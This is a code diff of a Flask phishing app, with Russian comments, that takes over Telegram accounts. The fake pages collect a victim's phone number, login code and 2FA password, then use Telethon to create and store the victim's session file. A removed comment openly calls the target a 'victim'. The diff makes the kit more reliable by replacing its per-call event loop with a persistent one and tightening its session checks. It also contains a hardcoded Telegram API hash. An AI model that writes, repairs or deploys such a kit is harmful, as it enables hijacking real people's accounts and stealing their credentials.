@@ -12,27 +12,22 @@ API_HASH = "b18441a1ff607e10a989891a5462e627"
 app = Flask(__name__)
 clients = {}
 
-def run_async(coro):
-    result = None
-    exception = None
-    def target():
-        nonlocal result, exception
-        try:
-            loop = asyncio.new_event_loop()
-            asyncio.set_event_loop(loop)
-            result = loop.run_until_complete(coro)
-        except Exception as e:
-            exception = e
-        finally:
-            loop.close()
-    thread = threading.Thread(target=target)
-    thread.start()
-    thread.join()
-    if exception:
-        raise exception
-    return result
+# --- ГЛОБАЛЬНЫЙ EVENT LOOP ---
+# Создаем отдельный поток, в котором всегда работает один и тот же event loop
+loop = asyncio.new_event_loop()
 
-# --- HTML ШАБЛОНЫ ---
+def start_loop(loop):
+    asyncio.set_event_loop(loop)
+    loop.run_forever()
+
+threading.Thread(target=start_loop, args=(loop,), daemon=True).start()
+
+def run_async(coro):
+    """Отправляет задачу в глобальный event loop и ждет результата"""
+    future = asyncio.run_coroutine_threadsafe(coro, loop)
+    return future.result(timeout=60)  # Ждем до 60 секунд
+# -----------------------------
+
 HTML_FORM = """
 <!DOCTYPE html>
 <html lang="ru">
@@ -111,6 +106,7 @@ HTML_PASSWORD = """
         <input type="password" name="password" placeholder="Пароль 2FA" required style="padding:10px; font-size:16px;">
         <button type="submit" style="padding:10px; font-size:16px;">Войти</button>
     </form>
+    {% if error %}<div style="color:red;">{{ error }}</div>{% endif %}
 </body>
 </html>
 """
@@ -125,7 +121,6 @@ def index():
         async def start_login():
             client = TelegramClient(session_path, API_ID, API_HASH)
             await client.connect()
-            # Проверяем, нет ли уже активной сессии (если жертва обновила страницу)
             if not await client.is_user_authorized():
                 sent_code = await client.send_code_request(phone)
                 return client, sent_code.phone_code_hash
@@ -134,7 +129,6 @@ def index():
         try:
             client, p_hash = run_async(start_login())
             if p_hash is None:
-                # Если уже авторизован (такое бывает при перезагрузке)
                  return "<script>window.location.href='https://web.telegram.org';</script>"
                  
             clients[phone] = {"client": client, "hash": p_hash, "session_path": session_path}
@@ -146,26 +140,14 @@ def index():
 @app.route("/code", methods=["POST"])
 def code():
     phone = request.form.get("phone_hidden")
-    if not phone: return "Ошибка: сессия не найдена."
+    if not phone or phone not in clients: return "Ошибка: сессия не найдена."
     code = request.form.get("code", "").replace(" ", "")
-    
-    # Если сервер перезапустился, clients[phone] может быть пустым.
-    # Мы восстанавливаем клиент из файла .session
-    if phone not in clients:
-        session_path = f"session_{phone.replace('+','')}.session"
-        client = TelegramClient(session_path, API_ID, API_HASH)
-        run_async(client.connect())
-        # Хэш кода мы уже не знаем, но Telethon попробует авторизоваться по сессии
-        clients[phone] = {"client": client, "hash": None, "session_path": session_path}
-    
     data = clients[phone]
     
     async def finish_login():
         try:
-            if data["hash"]:
-                await data["client"].sign_in(phone, code, phone_code_hash=data["hash"])
-            else:
-                await data["client"].sign_in(phone, code)
+            # Используем тот же клиент, что и при запросе кода
+            await data["client"].sign_in(phone, code, phone_code_hash=data["hash"])
             return await data["client"].get_me()
         except SessionPasswordNeededError:
             return "2FA"
@@ -177,7 +159,6 @@ def code():
     if result == "2FA":
         return render_template_string(HTML_PASSWORD, phone=phone)
     elif isinstance(result, str):
-        # Выводим точную ошибку из Telegram для отладки
         return render_template_string(HTML_CODE, error=f"Ошибка: {result}", phone=phone)
     else:
         print(f"[+] Сессия успешно создана: {data['session_path']}")
@@ -187,12 +168,8 @@ def code():
 @app.route("/password", methods=["POST"])
 def password():
     phone = request.form.get("phone_hidden")
-    if not phone: return "Ошибка"
+    if not phone or phone not in clients: return "Ошибка: сессия истекла. Начните заново."
     password = request.form.get("password", "")
-    
-    if phone not in clients:
-        return "Ошибка: сессия истекла. Начните заново."
-        
     data = clients[phone]
     
     async def finish_2fa():
